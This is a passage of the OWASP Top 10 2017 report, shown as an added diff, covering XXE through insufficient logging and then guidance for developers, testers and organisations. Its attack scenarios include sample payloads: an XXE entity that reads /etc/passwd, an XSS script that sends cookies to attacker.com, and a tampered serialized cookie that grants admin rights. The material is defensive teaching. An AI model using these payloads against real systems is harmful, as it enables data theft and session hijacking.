+  the Billion Laughs attack.                                           applications with many integrations.
+
+                                                                     If these controls are not possible, consider using virtual
+                                                                     patching, API security gateways, or Web Application Firewalls
+                                                                     (WAFs) to detect, monitor, and block XXE attacks.
+
+Example Attack Scenarios                                             References
+
+Numerous public XXE issues have been discovered, including           OWASP
+attacking embedded devices. XXE occurs in a lot of unexpected
+places, including deeply nested dependencies. The easiest way        • OWASP Application Security Verification Standard
+is to upload a malicious XML file, if accepted:                      • OWASP Testing Guide: Testing for XML Injection
+                                                                     • OWASP XXE Vulnerability
+Scenario #1: The attacker attempts to extract data from the          • OWASP Cheat Sheet: XXE Prevention
+server:                                                              • OWASP Cheat Sheet: XML Security
+
+ <?xml version="1.0" encoding="ISO-8859-1"?>                         External
+   <!DOCTYPE foo [
+   <!ELEMENT foo ANY >                                               • CWE-611: Improper Restriction of XXE
+   <!ENTITY xxe SYSTEM "file:///etc/passwd" >]>                      • Billion Laughs Attack
+   <foo>&xxe;</foo>                                                  • SAML Security XML External Entity Attack
+                                                                     • Detecting and exploiting XXE in SAML Interfaces
+Scenario #2: An attacker probes the server's private network by
+changing the above ENTITY line to:
+
+  <!ENTITY xxe SYSTEM "https://192.168.1.1/private" >]>
+
+Scenario #3: An attacker attempts a denial-of-service attack by
+including a potentially endless file:
+
+  <!ENTITY xxe SYSTEM "file:///dev/random" >]>
+A5 Broken Access Control 11
+
+:2017
+
+Threat  Attack                                            Security                                Impacts
+Agents  Vectors                                           Weakness
+
+App. Specific Exploitability: 2            Prevalence: 2              Detectability: 2              Technical: 3 Business ?
+
+Exploitation of access control is a        Access control weaknesses are common due to the        The technical impact is attackers
+core skill of attackers. SAST and          lack of automated detection, and lack of effective     acting as users or administrators, or
+DAST tools can detect the absence of       functional testing by application developers.          users using privileged functions, or
+access control but cannot verify if it is                                                         creating, accessing, updating or
+functional when it is present. Access      Access control detection is not typically amenable to  deleting every record.
+control is detectable using manual         automated static or dynamic testing. Manual testing
+means, or possibly through                 is the best way to detect missing or ineffective       The business impact depends on the
+automation for the absence of access       access control, including HTTP method (GET vs          protection needs of the application
+controls in certain frameworks.            PUT, etc), controller, direct object references, etc.  and data.
+
+Is the Application Vulnerable?                                        How to Prevent
+
+Access control enforces policy such that users cannot act             Access control is only effective if enforced in trusted server-side
+outside of their intended permissions. Failures typically lead to     code or server-less API, where the attacker cannot modify the
+unauthorized information disclosure, modification or destruction      access control check or metadata.
+of all data, or performing a business function outside of the limits
+of the user. Common access control vulnerabilities include:           • With the exception of public resources, deny by default.
+
+• Bypassing access control checks by modifying the URL,               • Implement access control mechanisms once and re-use them
+  internal application state, or the HTML page, or simply using a       throughout the application, including minimizing CORS usage.
+  custom API attack tool.
+                                                                      • Model access controls should enforce record ownership, rather
+• Allowing the primary key to be changed to another users               than accepting that the user can create, read, update, or delete
+  record, permitting viewing or editing someone else's account.         any record.
+
+• Elevation of privilege. Acting as a user without being logged in,   • Unique application business limit requirements should be
+  or acting as an admin when logged in as a user.                       enforced by domain models.
+
+• Metadata manipulation, such as replaying or tampering with a        • Disable web server directory listing and ensure file metadata
+  JSON Web Token (JWT) access control token or a cookie or              (e.g. .git) and backup files are not present within web roots.
+  hidden field manipulated to elevate privileges, or abusing JWT
+  invalidation                                                        • Log access control failures, alert admins when appropriate
+                                                                        (e.g. repeated failures).
+• CORS misconfiguration allows unauthorized API access.
+                                                                      • Rate limit API and controller access to minimize the harm from
+• Force browsing to authenticated pages as an unauthenticated           automated attack tooling.
+  user or to privileged pages as a standard user. Accessing API
+  with missing access controls for POST, PUT and DELETE.              • JWT tokens should be invalidated on the server after logout.
+
+                                                                      Developers and QA staff should include functional access control
+                                                                      unit and integration tests.
+
+Example Attack Scenarios                                              References
+
+Scenario #1: The application uses unverified data in a SQL call       OWASP
+that is accessing account information:
+                                                                      • OWASP Proactive Controls: Access Controls
+ pstmt.setString(1, request.getParameter("acct"));                    • OWASP Application Security Verification Standard: V4 Access
+ ResultSet results = pstmt.executeQuery( );
+                                                                        Control
+An attacker simply modifies the 'acct' parameter in the browser to    • OWASP Testing Guide: Authorization Testing
+send whatever account number they want. If not properly               • OWASP Cheat Sheet: Access Control
+verified, the attacker can access any user's account.
+                                                                      External
+  http://example.com/app/accountInfo?acct=notmyacct
+                                                                      • CWE-22: Improper Limitation of a Pathname to a Restricted
+Scenario #2: An attacker simply force browses to target URLs.           Directory ('Path Traversal')
+Admin rights are required for access to the admin page.
+                                                                      • CWE-284: Improper Access Control (Authorization)
+ http://example.com/app/getappInfo                                    • CWE-285: Improper Authorization
+ http://example.com/app/admin_getappInfo                              • CWE-639: Authorization Bypass Through User-Controlled Key
+                                                                      • PortSwigger: Exploiting CORS Misconfiguration
+If an unauthenticated user can access either page, it’s a flaw. If a
+non-admin can access the admin page, this is a flaw.
+A6 Security Misconfiguration 12
+
+:2017
+
+Threat  Attack                                          Security                                Impacts
+Agents  Vectors                                         Weakness
+
+App. Specific Exploitability: 3          Prevalence: 3              Detectability: 3              Technical: 2 Business ?
+
+Attackers will often attempt to exploit  Security misconfiguration can happen at any level of   Such flaws frequently give attackers
+unpatched flaws or access default        an application stack, including the network services,  unauthorized access to some system
+accounts, unused pages, unprotected      platform, web server, application server, database,    data or functionality. Occasionally,
+files and directories, etc to gain       frameworks, custom code, and pre-installed virtual     such flaws result in a complete
+unauthorized access or knowledge of      machines, containers, or storage. Automated            system compromise.
+the system.                              scanners are useful for detecting misconfigurations,
+                                         use of default accounts or configurations,             The business impact depends on the
+                                         unnecessary services, legacy options, etc.             protection needs of the application
+                                                                                                and data.
+
+Is the Application Vulnerable?                                      How to Prevent
+
+The application might be vulnerable if the application is:          Secure installation processes should be implemented, including:
+                                                                    • A repeatable hardening process that makes it fast and easy to
+• Missing appropriate security hardening across any part of the
+  application stack, or improperly configured permissions on          deploy another environment that is properly locked down.
+  cloud services.                                                     Development, QA, and production environments should all be
+                                                                      configured identically, with different credentials used in each
+• Unnecessary features are enabled or installed (e.g.                 environment. This process should be automated to minimize
+  unnecessary ports, services, pages, accounts, or privileges).       the effort required to setup a new secure environment.
+                                                                    • A minimal platform without any unnecessary features,
+• Default accounts and their passwords still enabled and              components, documentation, and samples. Remove or do not
+  unchanged.                                                          install unused features and frameworks.
+                                                                    • A task to review and update the configurations appropriate to
+• Error handling reveals stack traces or other overly informative     all security notes, updates and patches as part of the patch
+  error messages to users.                                            management process (see A9:2017-Using Components with
+                                                                      Known Vulnerabilities). In particular, review cloud storage
+• For upgraded systems, latest security features are disabled or      permissions (e.g. S3 bucket permissions).
+  not configured securely.                                          • A segmented application architecture that provides effective,
+                                                                      secure separation between components or tenants, with
+• The security settings in the application servers, application       segmentation, containerization, or cloud security groups.
+  frameworks (e.g. Struts, Spring, ASP.NET), libraries,             • Sending security directives to clients, e.g. Security Headers.
+  databases, etc. not set to secure values.                         • An automated process to verify the effectiveness of the
+                                                                      configurations and settings in all environments.
+• The server does not send security headers or directives or they
+  are not set to secure values.                                     References
+
+• The software is out of date or vulnerable (see A9:2017-Using      OWASP
+  Components with Known Vulnerabilities).
+                                                                    • OWASP Testing Guide: Configuration Management
+Without a concerted, repeatable application security                • OWASP Testing Guide: Testing for Error Codes
+configuration process, systems are at a higher risk.                • OWASP Security Headers Project
+                                                                    For additional requirements in this area, see the Application
+Example Attack Scenarios                                            Security Verification Standard V19 Configuration.
+
+Scenario #1: The application server comes with sample               External
+applications that are not removed from the production server.
+These sample applications have known security flaws attackers       • NIST Guide to General Server Hardening
+use to compromise the server. If one of these applications is the   • CWE-2: Environmental Security Flaws
+admin console, and default accounts weren’t changed the             • CWE-16: Configuration
+attacker logs in with default passwords and takes over.             • CWE-388: Error Handling
+                                                                    • CIS Security Configuration Guides/Benchmarks
+Scenario #2: Directory listing is not disabled on the server. An
+attacker discovers they can simply list directories. The attacker   • Amazon S3 Bucket Discovery and Enumeration
+finds and downloads the compiled Java classes, which they
+decompile and reverse engineer to view the code. The attacker
+then finds a serious access control flaw in the application.
+
+Scenario #3: The application server’s configuration allows de-
+tailed error messages, e.g. stack traces, to be returned to users.
+This potentially exposes sensitive information or underlying flaws
+such as component versions that are known to be vulnerable.
+
+Scenario #4: A cloud service provider has default sharing
+permissions open to the Internet by other CSP users. This allows
+sensitive data stored within cloud storage to be accessed.
+A7 Cross-Site Scripting (XSS) 13
+
+:2017
+
+Threat  Attack                                          Security                             Impacts
+Agents  Vectors                                         Weakness
+
+App. Specific Exploitability: 3          Prevalence: 3               Detectability: 3          Technical: 2 Business ?
+
+Automated tools can detect and           XSS is the second most prevalent issue in the       The impact of XSS is moderate for
+exploit all three forms of XSS, and      OWASP Top 10, and is found in around two-thirds of  reflected and DOM XSS, and severe
+there are freely available exploitation  all applications.                                   for stored XSS, with remote code
+frameworks.                                                                                  execution on the victim's browser,
+                                         Automated tools can find some XSS problems          such as stealing credentials,
+                                         automatically, particularly in mature technologies  sessions, or delivering malware to the
+                                         such as PHP, J2EE / JSP, and ASP.NET.               victim.
+
+Is the Application Vulnerable?                                       How to Prevent
+
+There are three forms of XSS, usually targeting users' browsers:     Preventing XSS requires separation of untrusted data from
+                                                                     active browser content. This can be achieved by:
+Reflected XSS: The application or API includes unvalidated and       • Using frameworks that automatically escape XSS by design,
+unescaped user input as part of HTML output. A successful
+attack can allow the attacker to execute arbitrary HTML and            such as the latest Ruby on Rails, React JS. Learn the
+JavaScript in the victim’s browser. Typically the user will need to    limitations of each framework's XSS protection and
+interact with some malicious link that points to an attacker-          appropriately handle the use cases which are not covered.
+controlled page, such as malicious watering hole websites,           • Escaping untrusted HTTP request data based on the context in
+advertisements, or similar.                                            the HTML output (body, attribute, JavaScript, CSS, or URL) will
+                                                                       resolve Reflected and Stored XSS vulnerabilities. The OWASP
+Stored XSS: The application or API stores unsanitized user             Cheat Sheet 'XSS Prevention' has details on the required data
+input that is viewed at a later time by another user or an             escaping techniques.
+administrator. Stored XSS is often considered a high or critical     • Applying context-sensitive encoding when modifying the
+risk.                                                                  browser document on the client side acts against DOM XSS.
+                                                                       When this cannot be avoided, similar context sensitive
+DOM XSS: JavaScript frameworks, single-page applications, and          escaping techniques can be applied to browser APIs as
+APIs that dynamically include attacker-controllable data to a          described in the OWASP Cheat Sheet 'DOM based XSS
+page are vulnerable to DOM XSS. Ideally, the application would         Prevention'.
+not send attacker-controllable data to unsafe JavaScript APIs.       • Enabling a Content Security Policy (CSP) is a defense-in-depth
+                                                                       mitigating control against XSS. It is effective if no other
+Typical XSS attacks include session stealing, account takeover,        vulnerabilities exist that would allow placing malicious code via
+MFA bypass, DOM node replacement or defacement (such as                local file includes (e.g. path traversal overwrites or vulnerable
+trojan login panels), attacks against the user's browser such as       libraries from permitted content delivery networks).
+malicious software downloads, key logging, and other client-side
+attacks.                                                             References
+
+Example Attack Scenario                                              OWASP
+
+Scenario 1: The application uses untrusted data in the               • OWASP Proactive Controls: Encode Data
+construction of the following HTML snippet without validation or     • OWASP Proactive Controls: Validate Data
+escaping:                                                            • OWASP Application Security Verification Standard: V5
+                                                                     • OWASP Testing Guide: Testing for Reflected XSS
+ (String) page += "<input name='creditcard' type='TEXT'              • OWASP Testing Guide: Testing for Stored XSS
+ value='" + request.getParameter("CC") + "'>";                       • OWASP Testing Guide: Testing for DOM XSS
+                                                                     • OWASP Cheat Sheet: XSS Prevention
+The attacker modifies the ‘CC’ parameter in the browser to:          • OWASP Cheat Sheet: DOM based XSS Prevention
+                                                                     • OWASP Cheat Sheet: XSS Filter Evasion
+ '><script>document.location=                                        • OWASP Java Encoder Project
+ 'http://www.attacker.com/cgi-bin/cookie.cgi?
+ foo='+document.cookie</script>'.                                    External
+
+This attack causes the victim’s session ID to be sent to the         • CWE-79: Improper neutralization of user supplied input
+attacker’s website, allowing the attacker to hijack the user’s       • PortSwigger: Client-side template injection
+current session.
+
+Note: Attackers can use XSS to defeat any automated Cross-
+Site Request Forgery ( CSRF) defense the application might
+employ.
+A8 Insecure Deserialization 14
+
+:2017
+
+Threat  Attack                                       Security                                                Impacts
+Agents  Vectors                                      Weakness
+                                                                                              Technical: 3 Business ?
+App. Specific Exploitability: 1       Prevalence: 2                   Detectability: 2
+                                                                                            The impact of deserialization flaws
+Exploitation of deserialization is    This issue is included in the Top 10 based on an      cannot be understated. These flaws
+somewhat difficult, as off the shelf  industry survey and not on quantifiable data.         can lead to remote code execution
+exploits rarely work without changes                                                        attacks, one of the most serious
+or tweaks to the underlying exploit   Some tools can discover deserialization flaws, but    attacks possible.
+code.                                 human assistance is frequently needed to validate
+                                      the problem. It is expected that prevalence data for  The business impact depends on the
+                                      deserialization flaws will increase as tooling is     protection needs of the application
+                                      developed to help identify and address it.            and data.
+
+Is the Application Vulnerable?                                        How to Prevent
+
+Applications and APIs will be vulnerable if they deserialize hostile  The only safe architectural pattern is not to accept serialized
+or tampered objects supplied by an attacker.                          objects from untrusted sources or to use serialization mediums
+This can result in two primary types of attacks:                      that only permit primitive data types.
+• Object and data structure related attacks where the attacker
+                                                                      If that is not possible, consider one of more of the following:
+  modifies application logic or achieves arbitrary remote code
+  execution if there are classes available to the application that    • Implementing integrity checks such as digital signatures on any
+  can change behavior during or after deserialization.                  serialized objects to prevent hostile object creation or data
+• Typical data tampering attacks, such as access-control-related        tampering.
+  attacks, where existing data structures are used but the content
+  is changed.                                                         • Enforcing strict type constraints during deserialization before
+                                                                        object creation as the code typically expects a definable set of
+Serialization may be used in applications for:                          classes. Bypasses to this technique have been demonstrated,
+• Remote- and inter-process communication (RPC/IPC)                     so reliance solely on this is not advisable.
+• Wire protocols, web services, message brokers
+• Caching/Persistence                                                 • Isolating and running code that deserializes in low privilege
+• Databases, cache servers, file systems                                environments when possible.
+• HTTP cookies, HTML form parameters, API authentication
+                                                                      • Logging deserialization exceptions and failures, such as where
+  tokens                                                                the incoming type is not the expected type, or the
+                                                                        deserialization throws exceptions.
+
+                                                                      • Restricting or monitoring incoming and outgoing network
+                                                                        connectivity from containers or servers that deserialize.
+
+                                                                      • Monitoring deserialization, alerting if a user deserializes
+                                                                        constantly.
+
+Example Attack Scenarios                                              References
+
+Scenario #1: A React application calls a set of Spring Boot           OWASP
+microservices. Being functional programmers, they tried to
+ensure that their code is immutable. The solution they came up        • OWASP Cheat Sheet: Deserialization
+with is serializing user state and passing it back and forth with     • OWASP Proactive Controls: Validate All Inputs
+each request. An attacker notices the "R00" Java object               • OWASP Application Security Verification Standard
+signature, and uses the Java Serial Killer tool to gain remote        • OWASP AppSecEU 2016: Surviving the Java Deserialization
+code execution on the application server.
+                                                                        Apocalypse
+Scenario #2: A PHP forum uses PHP object serialization to save        • OWASP AppSecUSA 2017: Friday the 13th JSON Attacks
+a "super" cookie, containing the user's user ID, role, password
+hash, and other state:                                                External
+
+ a:4:{i:0;i:132;i:1;s:7:"Mallory";i:2;s:4:"user";                     • CWE-502: Deserialization of Untrusted Data
+                                                                      • Java Unmarshaller Security
+   i:3;s:32:"b6a8b3bea87fe0e05022f8f3c88bc960";}                      • OWASP AppSec Cali 2015: Marshalling Pickles
+An attacker changes the serialized object to give themselves
+admin privileges:
+
+ a:4:{i:0;i:1;i:1;s:5:"Alice";i:2;s:5:"admin";
+   i:3;s:32:"b6a8b3bea87fe0e05022f8f3c88bc960";}
+A9 Using Components                                                                                    15
+
+:2017 with Known Vulnerabilities
+
+Threat  Attack                                           Security                             Impacts
+Agents  Vectors                                          Weakness
+
+App. Specific Exploitability: 2           Prevalence: 3              Detectability: 2           Technical: 2 Business ?
+
+While it is easy to find already-written  Prevalence of this issue is very widespread.        While some known vulnerabilities
+exploits for many known                   Component-heavy development patterns can lead to    lead to only minor impacts, some of
+vulnerabilities, other vulnerabilities    development teams not even understanding which      the largest breaches to date have
+require concentrated effort to develop    components they use in their application or API,    relied on exploiting known
+a custom exploit.                         much less keeping them up to date.                  vulnerabilities in components.
+                                                                                              Depending on the assets you are
+                                          Some scanners such as retire.js help in detection,  protecting, perhaps this risk should
+                                          but determining exploitability requires additional  be at the top of the list.
+                                          effort.
+
+Is the Application Vulnerable?                                       How to Prevent
+
+You are likely vulnerable:                                           There should be a patch management process in place to:
+
+• If you do not know the versions of all components you use          • Remove unused dependencies, unnecessary features,
+  (both client-side and server-side). This includes components         components, files, and documentation.
+  you directly use as well as nested dependencies.
+                                                                     • Continuously inventory the versions of both client-side and
+• If software is vulnerable, unsupported, or out of date. This         server-side components (e.g. frameworks, libraries) and their
+  includes the OS, web/application server, database                    dependencies using tools like versions, DependencyCheck,
+  management system (DBMS), applications, APIs and all                 retire.js, etc. Continuously monitor sources like CVE and NVD
+  components, runtime environments, and libraries.                     for vulnerabilities in the components. Use software composition
+                                                                       analysis tools to automate the process. Subscribe to email
+• If you do not scan for vulnerabilities regularly and subscribe to    alerts for security vulnerabilities related to components you
+  security bulletins related to the components you use.                use.
+
+• If you do not fix or upgrade the underlying platform,              • Only obtain components from official sources over secure links.
+  frameworks, and dependencies in a risk-based, timely fashion.        Prefer signed packages to reduce the chance of including a
+  This commonly happens in environments when patching is a             modified, malicious component.
+  monthly or quarterly task under change control, which leaves
+  organizations open to many days or months of unnecessary           • Monitor for libraries and components that are unmaintained or
+  exposure to fixed vulnerabilities.                                   do not create security patches for older versions. If patching is
+                                                                       not possible, consider deploying a virtual patch to monitor,
+• If software developers do not test the compatibility of updated,     detect, or protect against the discovered issue.
+  upgraded, or patched libraries.
+                                                                     Every organization must ensure that there is an ongoing plan for
+• If you do not secure the components' configurations                monitoring, triaging, and applying updates or configuration
+  (see A6:2017-Security Misconfiguration).                           changes for the lifetime of the application or portfolio.
+
+Example Attack Scenarios                                             References
+
+Scenario #1: Components typically run with the same privileges       OWASP
+as the application itself, so flaws in any component can result in
+serious impact. Such flaws can be accidental (e.g. coding error)     • OWASP Application Security Verification Standard: V1
+or intentional (e.g. backdoor in component). Some example              Architecture, design and threat modelling
+exploitable component vulnerabilities discovered are:
+• CVE-2017-5638, a Struts 2 remote code execution vulnerability      • OWASP Dependency Check (for Java and .NET libraries)
+                                                                     • OWASP Testing Guide: Map Application Architecture (OTG-
+  that enables execution of arbitrary code on the server, has
+  been blamed for significant breaches.                                INFO-010)
+• While internet of things (IoT) are frequently difficult or         • OWASP Virtual Patching Best Practices
+  impossible to patch, the importance of patching them can be
+  great (e.g. biomedical devices).                                   External
+
+There are automated tools to help attackers find unpatched or        • The Unfortunate Reality of Insecure Libraries
+misconfigured systems. For example, the Shodan IoT search            • MITRE Common Vulnerabilities and Exposures (CVE) search
+engine can help you find devices that still suffer from              • National Vulnerability Database (NVD)
+the Heartbleed vulnerability that was patched in April 2014.         • Retire.js for detecting known vulnerable JavaScript libraries
+                                                                     • Node Libraries Security Advisories
+                                                                     • Ruby Libraries Security Advisory Database and Tools
+A10 Insufficient                                                                               16
+
+:2017 Logging & Monitoring
+
+Threat  Attack                                           Security                                               Impacts
+Agents  Vectors                                          Weakness
+                                                                                                Technical: 2 Business ?
+App. Specific Exploitability: 2           Prevalence: 3               Detectability: 1
+                                                                                               Most successful attacks start with
+Exploitation of insufficient logging and  This issue is included in the Top 10 based on an     vulnerability probing. Allowing such
+monitoring is the bedrock of nearly       industry survey.                                     probes to continue can raise the
+every major incident.                                                                          likelihood of successful exploit to
+                                          One strategy for determining if you have sufficient  nearly 100%.
+Attackers rely on the lack of             monitoring is to examine the logs following
+monitoring and timely response to         penetration testing. The testers’ actions should be  In 2016, identifying a breach took an
+achieve their goals without being         recorded sufficiently to understand what damages     average of 191 days – plenty of time
+detected.                                 they may have inflicted.                             for damage to be inflicted.
+
+Is the Application Vulnerable?                                        How to Prevent
+
+Insufficient logging, detection, monitoring and active response       As per the risk of the data stored or processed by the
+occurs any time:                                                      application:
+
+• Auditable events, such as logins, failed logins, and high-value     • Ensure all login, access control failures, and server-side input
+  transactions are not logged.                                          validation failures can be logged with sufficient user context to
+                                                                        identify suspicious or malicious accounts, and held for sufficient
+• Warnings and errors generate no, inadequate, or unclear log           time to allow delayed forensic analysis.
+  messages.
+                                                                      • Ensure that logs are generated in a format that can be easily
+• Logs of applications and APIs are not monitored for suspicious        consumed by a centralized log management solutions.
+  activity.
+                                                                      • Ensure high-value transactions have an audit trail with integrity
+• Logs are only stored locally.                                         controls to prevent tampering or deletion, such as append-only
+                                                                        database tables or similar.
+• Appropriate alerting thresholds and response escalation
+  processes are not in place or effective.                            • Establish effective monitoring and alerting such that suspicious
+                                                                        activities are detected and responded to in a timely fashion.
+• Penetration testing and scans by DAST tools (such as OWASP
+  ZAP) do not trigger alerts.                                         • Establish or adopt an incident response and recovery plan,
+                                                                        such as NIST 800-61 rev 2 or later.
+• The application is unable to detect, escalate, or alert for active
+  attacks in real time or near real time.                             There are commercial and open source application protection
+                                                                      frameworks such as OWASP AppSensor, web application
+You are vulnerable to information leakage if you make logging         firewalls such as ModSecurity with the OWASP ModSecurity
+and alerting events visible to a user or an attacker (see A3:2017-    Core Rule Set, and log correlation software with custom
+Sensitive Information Exposure).                                      dashboards and alerting.
+
+Example Attack Scenarios                                              References
+
+Scenario #1: An open source project forum software run by a           OWASP
+small team was hacked using a flaw in its software. The
+attackers managed to wipe out the internal source code                • OWASP Proactive Controls: Implement Logging and Intrusion
+repository containing the next version, and all of the forum            Detection
+contents. Although source could be recovered, the lack of
+monitoring, logging or alerting led to a far worse breach. The        • OWASP Application Security Verification Standard: V8 Logging
+forum software project is no longer active as a result of this          and Monitoring
+issue.
+                                                                      • OWASP Testing Guide: Testing for Detailed Error Code
+Scenario #2: An attacker uses scans for users using a common          • OWASP Cheat Sheet: Logging
+password. They can take over all accounts using this password.
+For all other users, this scan leaves only one false login behind.    External
+After some days, this may be repeated with a different password.
+                                                                      • CWE-223: Omission of Security-relevant Information
+Scenario #3: A major US retailer reportedly had an internal           • CWE-778: Insufficient Logging
+malware analysis sandbox analyzing attachments. The sandbox
+software had detected potentially unwanted software, but no one
+responded to this detection. The sandbox had been producing
+warnings for some time before the breach was detected due to
+fraudulent card transactions by an external bank.
++D What’s Next for Developers 17
+
+Establish & Use Repeatable Security Processes and Standard Security Controls
+
+Whether you are new to web application security or already very familiar with these risks, the task of producing a secure web
+application or fixing an existing one can be difficult. If you have to manage a large application portfolio, this task can be
+daunting.
+To help organizations and developers reduce their application security risks in a cost-effective manner, OWASP has
+produced numerous free and open resources that you can use to address application security in your organization. The
+following are some of the many resources OWASP has produced to help organizations produce secure web applications and
+APIs. On the next page, we present additional OWASP resources that can assist organizations in verifying the security of
+their applications and APIs.
+
+ Application  To produce a secure web application, you must define what secure means for that application.
+    Security  OWASP recommends you use the OWASP Application Security Verification Standard (ASVS) as a
+              guide for setting the security requirements for your application(s). If you’re outsourcing, consider
+Requirements  the OWASP Secure Software Contract Annex. Note: The annex is for US contract law, so please
+              consult qualified legal advice before using the sample annex.
+
+Application   Rather than retrofitting security into your applications and APIs, it is far more cost effective to
+   Security   design the security in from the start. OWASP recommends the OWASP Prevention Cheat Sheets
+              as a good starting point for guidance on how to design security in from the beginning.
+Architecture
+
+Standard      Building strong and usable security controls is difficult. Using a set of standard security controls
+Security      radically simplifies the development of secure applications and APIs. The OWASP Proactive
+Controls      Controls is a good starting point for developers, and many modern frameworks now come with
+              standard and effective security controls for authorization, validation, CSRF prevention, etc.
+
+    Secure    To improve the process your organization follows when building applications and APIs, OWASP
+Development   recommends the OWASP Software Assurance Maturity Model (SAMM). This model helps
+              organizations formulate and implement a strategy for software security that is tailored to the
+   Lifecycle  specific risks facing their organization.
+
+Application   The OWASP Education Project provides training materials to help educate developers on web
+  Security    application security. For hands-on learning about vulnerabilities, try OWASP WebGoat,
+Education     WebGoat.NET, OWASP NodeJS Goat, OWASP Juice Shop Project or the OWASP Broken Web
+              Applications Project. To stay current, come to an OWASP AppSec Conference, OWASP
+              Conference Training, or local OWASP Chapter meetings.
+
+There are numerous additional OWASP resources available for your use. Please visit the OWASP Projects page, which lists all the
+Flagship, Labs, and Incubator projects in the OWASP project inventory. Most OWASP resources are available on our wiki, and
+many OWASP documents can be ordered in hardcopy or as eBooks.
+ +T What’s Next for Security Testers 18
+
+Establish Continuous Application Security Testing
+
+Building code securely is important. But it’s critical to verify that the security you intended to build is actually present, correctly
+implemented, and used everywhere it is supposed to be. The goal of application security testing is to provide this evidence.
+The work is difficult and complex, and modern high-speed development processes like Agile and DevOps have put extreme
+pressure on traditional approaches and tools. So we strongly encourage you to put some thought into how you are going to
+focus on what’s important across your entire application portfolio, and do it cost-effectively.
+
+Modern risks move quickly, so the days of scanning or penetration testing an application for vulnerabilities once every year or
+so are long gone. Modern software development requires continuous application security testing across the entire software
+development lifecycle. Look to enhance existing development pipelines with security automation that doesn’t slow
+development. Whatever approach you choose, consider the annual cost to test, triage, remediate, retest, and redeploy a
+single application, multiplied by the size of your application portfolio.
+
+Understand    Before you start testing, be sure you understand what’s important to spend time on. Priorities
+ the Threat   come from the threat model, so if you don’t have one, you need to create one before testing.
+              Consider using OWASP ASVS and the OWASP Testing Guide as an input and don’t rely on tool
+    Model     vendors to decide what’s important for your business.
+
+Understand    Your approach to application security testing must be highly compatible with the people,
+    Your      processes, and tools you use in your software development lifecycle (SDLC). Attempts to force
+    SDLC      extra steps, gates, and reviews are likely to cause friction, get bypassed, and struggle to scale.
+              Look for natural opportunities to gather security information and feed it back into your process.
+
+ Testing      Choose the simplest, fastest, most accurate technique to verify each requirement. The OWASP
+Strategies    Security Knowledge Framework and OWASP Application Security Verification Standard can be
+              great sources of functional and nonfunctional security requirements in your unit and integration
+              testing. Be sure to consider the human resources required to deal with false positives from the
+              use of automated tooling, as well as the serious dangers of false negatives.
+
+Achieving     You don’t have to start out testing everything. Focus on what’s important and expand your
+Coverage      verification program over time. That means expanding the set of security defenses and risks that
+              are being automatically verified as well as expanding the set of applications and APIs being
+    and       covered. The goal is to achieve a state where the essential security of all your applications and
+Accuracy      APIs is verified continuously.
+
+     Clearly  No matter how good you are at testing, it won’t make any difference unless you communicate it
+Communicate   effectively. Build trust by showing you understand how the application works. Describe clearly
+              how it can be abused without “lingo” and include an attack scenario to make it real. Make a
+   Findings   realistic estimation of how hard the vulnerability is to discover and exploit, and how bad that
+              would be. Finally, deliver findings in the tools development teams are already using, not PDF
+              files.
++O What’s Next for Organizations 19
+
+Start Your Application Security Program Now
+
+Application security is no longer optional. Between increasing attacks and regulatory pressures, organizations must establish
+effective processes and capabilities for securing their applications and APIs. Given the staggering amount of code in the
+numerous applications and APIs already in production, many organizations are struggling to get a handle on the enormous
+volume of vulnerabilities.
+
+OWASP recommends organizations establish an application security program to gain insight and improve security across
+their applications and APIs. Achieving application security requires many different parts of an organization to work together
+efficiently, including security and audit, software development, business, and executive management. Security should be
+visible and measurable, so that all the different players can see and understand the organization’s application security
+posture. Focus on the activities and outcomes that actually help improve enterprise security by eliminating or reducing risk.
+OWASP SAMM and the OWASP Application Security Guide for CISOs is the source of most of the key activities in this list.
+
+Get Started    • Document all applications and associated data assets. Larger organizations should consider
+                 implementing a Configuration Management Database (CMDB) for this purpose.
+
+               • Establish an application security program and drive adoption.
+
+               • Conduct a capability gap analysis comparing your organization to your peers to define key
+                 improvement areas and an execution plan.
+
+               • Gain management approval and establish an application security awareness campaign for the
+                 entire IT organization.
+
+Risk Based     • Identify the protection needs of your application portfolio from a business perspective. This
+ Portfolio       should be driven in part by privacy laws and other regulations relevant to the data asset being
+ Approach        protected.
+
+               • Establish a common risk rating model with a consistent set of likelihood and impact factors
+                 reflective of your organization's tolerance for risk.
+
+               • Accordingly measure and prioritize all your applications and APIs. Add the results to your CMDB.
+
+               • Establish assurance guidelines to properly define coverage and level of rigor required.
+
+Enable with    • Establish a set of focused policies and standards that provide an application security baseline for
+  a Strong       all development teams to adhere to.
+
+Foundation     • Define a common set of reusable security controls that complement these policies and standards
+                 and provide design and development guidance on their use.
+
+               • Establish an application security training curriculum that is required and targeted to different
+                 development roles and topics.
+
+ Integrate     • Define and integrate secure implementation and verification activities into existing development
+ Security        and operational processes. Activities include threat modeling, secure design and design review,
+                 secure coding and code review, penetration testing, and remediation.
+    into
+ Existing      • Provide subject matter experts and support services for development and project teams to be
+Processes        successful.
+
+   Provide     • Manage with metrics. Drive improvement and funding decisions based on the metrics and
+Management       analysis data captured. Metrics include adherence to security practices and activities,
+                 vulnerabilities introduced, vulnerabilities mitigated, application coverage, defect density by type
+   Visibility    and instance counts, etc.
+
+               • Analyze data from the implementation and verification activities to look for root cause and
+                 vulnerability patterns to drive strategic and systemic improvements across the enterprise.
+                 Learn from mistakes and offer positive incentives to promote improvements.
++A Managers What’s Next for Application 20
+
+Manage the Full Application Lifecycle
+
+Applications belong to the most complex systems humans regularly create and maintain. IT management for an application
+should be performed by IT specialists who are responsible for the overall IT lifecycle of an application. We suggest
+establishing the role of application manager as technical counterpart to the application owner. The application manager is in
+charge of the whole application lifecycle from the IT perspective, from collecting the requirements until the process of retiring
+systems, which is often overlooked.
+
+Requirements  • Collect and negotiate the business requirements for an application with the business, including the
+and Resource    protection requirements with regard to confidentiality, authenticity, integrity and availability of all data
+Management      assets, and the expected business logic.
+
+              • Compile the technical requirements including functional and nonfunctional security requirements.
+
+              • Plan and negotiate the budget that covers all aspects of design, build, testing and operation, including
+                security activities.
+
+Request for   • Negotiate the requirements with internal or external developers, including guidelines and security
+ Proposals      requirements with respect to your security program, e.g. SDLC, best practices.
+ (RFP) and
+Contracting   • Rate the fulfillment of all technical requirements, including a planning and design phase.
+
+              • Negotiate all technical requirements, including design, security, and service level agreements (SLA).
+
+              • Adopt templates and checklists, such as OWASP Secure Software Contract Annex.
+                Note: The annex is for US contract law, so please consult qualified legal advice before using the
+                sample annex.
+
+Planning and  • Negotiate planning and design with the developers and internal shareholders, e.g. security specialists.
+    Design
+              • Define the security architecture, controls, and countermeasures appropriate to the protection needs
